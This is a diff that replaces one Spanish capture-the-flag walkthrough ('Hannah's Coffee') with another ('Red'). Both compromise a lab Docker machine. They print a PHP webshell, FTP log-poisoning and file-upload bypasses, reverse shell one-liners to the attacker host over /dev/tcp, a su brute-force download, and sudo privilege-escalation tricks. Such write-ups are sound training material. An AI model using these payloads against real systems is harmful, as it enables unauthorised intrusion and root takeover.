@@ -1,258 +1,442 @@
-# Hannah's Coffee
+# Red
 
-Dificulta&#x64;**:** Fácil
+**Dificultad:** Fácil
 
-***
+### Reconocimiento
 
-### Enumeración
-
-Verificamos conectividad con la máquina objetivo:
+Empezamos comprobando conectividad con la máquina objetivo:
 
 ```bash
 ping -c 1 172.17.0.2
 ```
 
-Escaneo completo de puertos:
+Lanzamos un escaneo completo de puertos:
 
 ```bash
-sudo nmap -p- -sS --min-rate 1000 -vvv -n -Pn 172.17.0.2 -oG allPorts
+sudo nmap -p- -sS --min-rate 1000 -n -vvv -Pn 172.17.0.2 -oG allPorts
 ```
 
-Puertos abiertos:
+Resultado relevante:
 
 ```
-PORT   STATE SERVICE
 21/tcp open  ftp
 80/tcp open  http
 ```
 
-Enumeración de versiones y servicios:
+Enumeramos versiones y scripts básicos:
 
 ```bash
-sudo nmap -p21,80 -sVC 172.17.0.2 -o targeted
+sudo nmap -p21,80 -sCV 172.17.0.2 -oN targeted
 ```
 
-Resultado relevante:
+Hallazgos:
 
 ```
-PORT   STATE SERVICE VERSION
 21/tcp open  ftp     vsftpd 3.0.5
-80/tcp open  http    Apache httpd 2.4.68 (Debian)
-|_http-title: Hannah's Coffee
+| ftp-anon: Anonymous FTP login allowed (FTP code 230)
+|_-r--r--r--    1 65534    65534          33 Sep 12  2024 anon.txt
+
+80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
 ```
 
-Identificamos la tecnología web:
+También identificamos la web con `whatweb`:
 
 ```bash
-whatweb http://172.17.0.2:80
+whatweb -v http://172.17.0.2:80
 ```
 
-Enumeramos directorios y archivos web:
+La web mostraba la página por defecto de Apache en Ubuntu.
 
-```bash
-gobuster dir -u http://172.17.0.2 -w /usr/share/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt -x php,html,txt,json
-```
+#### FTP anónimo
 
-Resultados relevantes:
-
-```
-index.php
-/pages/
-server-status        (Status: 403)
-```
-
-#### Enumeración web y parámetro `page`
-
-Al revisar la aplicación, se observó que utilizaba el parámetro `page` para cargar contenido dinámico. Por ejemplo:
-
-```
-http://172.17.0.2/index.php?page=menu
-```
-
-Esto cargaba la sección de menú. El parámetro `page` ya sugería una posible inclusión dinámica de archivos.
-
-También se probó acceso FTP anónimo, sin éxito:
+El servidor FTP permitía login anónimo. Nos conectamos y descargamos `anon.txt`:
 
 ```bash
 ftp 172.17.0.2
+```
+
+```
 Name: anonymous
-Password: (cualquiera)
-530 Login incorrect.
+Password: [vacío]
 ```
 
-#### Descubrimiento del parámetro `studio`
+```ftp
+ls
+get anon.txt
+quit
+```
 
-Realizamos fuzzing de nombres de parámetros GET:
+El contenido del archivo era:
 
 ```bash
-ffuf -c -u "http://172.17.0.2/index.php?FUZZ=id" \
-     -w /usr/share/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-lowercase-2.3-big.txt \
-     -fw 198
+cat anon.txt
 ```
 
-Resultado relevante:
-
 ```
-studio [Status: 200, Size: 637, Words: 145, Lines: 25]
+53dd9c6005f3cdfc5a69c5c07388016d
 ```
 
-Se filtraron las respuestas de 198 palabras (página por defecto) y `studio` destacó por tener 145 palabras. Esto confirmó que el parámetro existía y que la aplicación lo procesaba.
+Es un hash de 32 caracteres hexadecimales, con pinta de MD5.
 
-#### Confirmación del LFI
+#### Enumeración web
 
-Fuzzing de valores LFI sobre el parámetro `studio`:
+Lanzamos `ffuf` contra el servidor web. En la primera pasada había mucho ruido porque la página por defecto devolvía siempre un tamaño de `11008` bytes. Para filtrarlo:
 
 ```bash
-ffuf -u "http://172.17.0.2/index.php?studio=FUZZ" \
-     -w LFI-Payload-List/LFI\ payloads.txt -fs 0
+ffuf -c -u "http://172.17.0.2/FUZZ" \
+  -w /usr/share/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-lowercase-2.3-medium.txt \
+  -e .php,.py,.html,.txt,.bak,.zip,.json \
+  -fs 11008
 ```
 
-Luego se ajustó el filtro:
+Rutas interesantes encontradas:
 
-```bash
-ffuf -u "http://172.17.0.2/index.php?studio=FUZZ" \
-     -w Security/hannah_coffe/LFI-Payload-List/LFI\ payloads.txt \
-     -fw 145 -o Security/hannah_coffe/result.html -of html
+```
+uploads                 [Status: 301]
+server-status           [Status: 403]
+file_upload.php         [Status: 200]
 ```
 
-Se identificó `/var/log/vsftpd.log` como archivo incluible.
+El punto clave era `file_upload.php`, un formulario de subida de archivos, y el directorio `uploads/`, donde probablemente se guardaban los archivos subidos.
 
 ***
 
 ### Explotación
 
-#### Log poisoning vía FTP
+Accedemos a:
 
-Nos conectamos por FTP introduciendo un nombre de usuario malicioso:
+```
+http://172.17.0.2/file_upload.php
+```
+
+El formulario permitía subir un archivo. La idea es subir una webshell PHP. Como el nombre del reto es **File**, se probó una extensión alternativa para saltar el filtro. En este caso funcionó `.phar`.
+
+Primero creamos la webshell. Es importante usar comillas simples o un heredoc para que `$_GET['cmd']` no sea interpretado por la shell local:
 
 ```bash
-ftp 172.17.0.2
-Name: <?php system($_GET['cmd']); ?>
-Password: (cualquiera)
+cat > test.phar <<'EOF'
+<?php system($_GET['cmd']); ?>
+EOF
 ```
 
-Aunque el login falla, `vsftpd` escribe el nombre de usuario en `/var/log/vsftpd.log`, envenenándolo con código PHP.
+Comprobamos el contenido:
 
-#### RCE a través del LFI
-
-Incluimos el log envenenado a través del parámetro `studio`:
-
-```
-http://172.17.0.2/index.php?studio=/var/log/vsftpd.log&cmd=id
+```bash
+cat test.phar
 ```
 
-El servidor interpreta el PHP del log y ejecuta `system($_GET['cmd'])`.
+```php
+<?php system($_GET['cmd']); ?>
+```
+
+Subimos el archivo. El formulario hacía la petición a `/subir_archivo.php` con los campos `archivo` y `submit`:
+
+```bash
+curl -i \
+  -F 'archivo=@test.phar;type=application/x-httpd-php-source' \
+  -F 'submit=Subir archivo' \
+  http://172.17.0.2/subir_archivo.php
+```
+
+Respuesta del servidor:
+
+```
+El archivo test.phar ha sido subido con exito.
+```
+
+El archivo quedó accesible en:
+
+```
+http://172.17.0.2/uploads/test.phar
+```
+
+Probamos ejecución de comandos:
+
+```bash
+curl 'http://172.17.0.2/uploads/test.phar?cmd=id'
+```
+
+Resultado:
+
+```
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+Con esto confirmamos **RCE** como el usuario `www-data`.
 
 #### Reverse shell
 
-Ponemos a la escucha un listener en la máquina atacante:
+Para obtener una shell interactiva, ponemos un listener en nuestra máquina:
 
 ```bash
 nc -lvnp 4444
 ```
 
-Lanzamos el payload a través del LFI:
+Y desde la webshell lanzamos una reverse shell hacia nuestra IP. En este caso, la IP del atacante dentro del entorno Docker era `172.17.0.1`:
+
+```bash
+curl "http://172.17.0.2/uploads/test.phar?cmd=bash+-c+'bash+-i+>%26+/dev/tcp/172.17.0.1/4444+0>%261'"
+```
+
+En el listener recibimos la conexión:
 
 ```
-http://172.17.0.2/index.php?studio=/var/log/vsftpd.log&cmd=bash%20-c%20%27bash%20-i%20%3E%26%20%2Fdev%2Ftcp%2F172.17.0.1%2F4444%200%3E%261%27
+Connection received on 172.17.0.2 60450
+www-data@8e37972c1cb3:/var/www/html/uploads$
 ```
 
-Recibimos una shell como `www-data`.
-
-#### Estabilización de la shell
-
-Dentro de la shell:
+La shell inicial no tiene TTY. Para estabilizarla:
 
 ```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
 ```
 
-Suspendemos con `Ctrl+Z` y en la máquina atacante:
+Suspendemos el listener con `Ctrl+Z` y en nuestra terminal local ejecutamos:
 
 ```bash
 stty raw -echo; fg
 ```
 
-De nuevo en la shell:
+De vuelta en la shell remota:
 
 ```bash
 export TERM=xterm-256color
-export SHELL=/bin/bash
+stty rows 48 cols 190
 ```
+
+Comprobamos el usuario:
+
+```bash
+id
+whoami
+pwd
+```
+
+```
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+www-data
+/var/www/html/uploads
+```
+
+#### Resumen del bypass
+
+* El formulario de subida no bloqueaba correctamente la extensión `.phar`.
+* Apache interpretaba el archivo subido en `/uploads/` como PHP.
+* La webshell permitía ejecutar comandos mediante el parámetro `cmd`.
+* El `Content-Type` usado fue `application/x-httpd-php-source`, aunque lo importante fue la extensión y que el servidor ejecutase el archivo.
 
 ***
 
-### Escalada
+### Escalada de privilegios
 
-Una vez dentro como `www-data`, enumeramos los privilegios disponibles:
+#### Enumeración inicial
+
+Desde la shell como `www-data` revisamos los usuarios con home:
+
+```bash
+cat /etc/passwd | grep "/home"
+```
+
+```
+fernando:x:1000:1000::/home/fernando:/bin/bash
+mario:x:1001:1001::/home/mario:/bin/bash
+julen:x:1002:1002::/home/julen:/bin/bash
+iker:x:1003:1003::/home/iker:/bin/bash
+```
+
+Los intentos manuales de `su` con contraseñas triviales fallaron:
+
+```bash
+su fernando
+su mario
+su julen
+su iker
+```
+
+```
+su: Authentication failure
+```
+
+#### Fuerza bruta de `su` con `suBF.sh`
+
+Para agilizar la búsqueda de credenciales, nos descargamos desde nuestra máquina un script de fuerza bruta de `su` y un diccionario de contraseñas comunes:
+
+```bash
+wget 172.17.0.1:8000/suBF.sh
+wget 172.17.0.1:8000/top12000.txt
+```
+
+Creamos un archivo con los usuarios objetivo:
+
+```bash
+echo -e "fernando\nmario\njulen\niker" > users.txt
+```
+
+Damos permisos de ejecución y lanzamos el script:
+
+```bash
+chmod u+x suBF.sh
+./suBF.sh -U users.txt -w top12000.txt
+```
+
+Resultado:
+
+```
+[+] Bruteforcing fernando...
+  You can login as fernando using password: chocolate
+[+] Bruteforcing mario...
+  You can login as mario using password: password123
+[+] Bruteforcing julen...
+[+] Bruteforcing iker...
+  Wordlist exhausted
+```
+
+Credenciales obtenidas:
+
+```
+fernando : chocolate
+mario    : password123
+```
+
+#### fernando → mario
+
+Nos autenticamos como `fernando`:
+
+```bash
+su fernando
+```
+
+```
+Password: chocolate
+```
+
+Desde `fernando` saltamos a `mario` con la contraseña encontrada:
+
+```bash
+su mario
+```
+
+```
+Password: password123
+```
+
+```
+mario@8e37972c1cb3:/home/fernando$
+```
+
+Comprobamos identidad:
+
+```bash
+id
+```
+
+```
+uid=1001(mario) gid=1001(mario) groups=1001(mario)
+```
+
+#### mario → julen
+
+Revisamos los privilegios `sudo` de `mario`:
 
 ```bash
 sudo -l
 ```
 
-Resultado:
-
 ```
-Matching Defaults entries for www-data on 65a42fd5ba8c:
-    env_reset, mail_badpass,
-    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin,
-    use_pty
-
-User www-data may run the following commands on 65a42fd5ba8c:
-    (hannah) NOPASSWD: /sbin/debugfs -w /opt/hannah_disk.img
+User mario may run the following commands on 8e37972c1cb3:
+    (julen) NOPASSWD: /usr/bin/awk
 ```
 
-#### ¿Qué es `debugfs`?
-
-`debugfs` es una herramienta de depuración para sistemas de archivos ext2/ext3/ext4. Permite inspeccionar y modificar el sistema de archivos a bajo nivel. Una de sus características es que puede ejecutar comandos del sistema mediante el prefijo `!`, lo que nos permite lanzar una shell en el contexto del usuario que ejecuta `debugfs`.
-
-Como `www-data` puede ejecutar `debugfs` como el usuario `hannah` sin contraseña, podemos obtener una shell como `hannah`:
+`awk` permite ejecutar comandos del sistema mediante `system()`, por lo que podemos usarlo para lanzar una shell como `julen`:
 
 ```bash
-sudo -u hannah /sbin/debugfs -w /opt/hannah_disk.img
+sudo -u julen awk 'BEGIN { system("/bin/bash") }'
 ```
 
-Dentro de `debugfs`:
-
 ```
-debugfs:  !/bin/sh
-$ whoami
-hannah
+julen@8e37972c1cb3:/home/fernando$
 ```
-
-#### Enumeración de capabilities
-
-Ya como `hannah`, buscamos binarios con capabilities especiales:
 
 ```bash
-getcap -r / 2>/dev/null
+id
 ```
 
-O simplemente listamos `/opt`:
+```
+uid=1002(julen) gid=1002(julen) groups=1002(julen)
+```
+
+#### julen → iker
+
+Revisamos los privilegios `sudo` de `julen`:
 
 ```bash
-ls -la /opt
+sudo -l
 ```
 
-Encontramos un binario llamado `priv-python` con la capability `cap_setuid+ep`. Esto significa que el binario puede cambiar su UID a cualquier valor, incluido `0` (root).
+```
+User julen may run the following commands on 8e37972c1cb3:
+    (iker) NOPASSWD: /usr/bin/env
+```
 
-#### ¿Qué son las capabilities?
-
-Las **capabilities** son una forma de otorgar privilegios específicos a un binario sin necesidad de que sea SUID root. En lugar de dar todos los privilegios de root, se le pueden conceder capacidades concretas como `cap_setuid`, `cap_net_raw`, etc. Si un binario tiene `cap_setuid+ep`, puede llamar a `setuid(0)` para convertirse en root.
-
-#### Payload de Python para escalar a root
-
-Como `hannah`, ejecutamos el binario `priv-python` con un script de Python que cambia el UID a 0 y lanza una shell:
+`env` permite ejecutar un binario arbitrario, por lo que lanzamos una shell como `iker`:
 
 ```bash
-./priv-python -c 'import os; os.setuid(0); os.execl("/bin/sh", "sh")'
+sudo -u iker env /bin/sh
 ```
 
-Resultado:
+```bash
+id
+```
 
 ```
-# whoami
+uid=1003(iker) gid=1003(iker) groups=1003(iker)
+```
+
+#### iker → root
+
+Revisamos los privilegios `sudo` de `iker`:
+
+```bash
+sudo -l
+```
+
+```
+User iker may run the following commands on 8e37972c1cb3:
+    (ALL) NOPASSWD: /usr/bin/python3 /home/iker/geo_ip.py
+```
+
+El script `geo_ip.py` es propiedad de `root` y no es escribible por `iker`:
+
+```bash
+ls -la /home/iker/
+```
+
+```
+-rw-r--r-- 1 root root 178 Sep 12  2024 geo_ip.py
+```
+
+Sin embargo, el directorio `/home/iker` **sí pertenece a `iker`**:
+
+```
+drwxrwx--- 1 iker iker 4096 Nov 26  2024 .
+```
+
+Esto permite borrar el archivo original y crear uno nuevo con contenido malicioso:
+
+```bash
+rm /home/iker/geo_ip.py
+echo 'import os; os.system("/bin/bash")' > /home/iker/geo_ip.py
+```
+
+Ejecutamos el script con `sudo` (que se ejecuta como `root`):
+
+```bash
+sudo /usr/bin/python3 /home/iker/geo_ip.py
+```
+
+```
+root@8e37972c1cb3:/home/iker# whoami
 root
 ```
 
-Hemos escalado a `root`.
+¡Somos **root**!
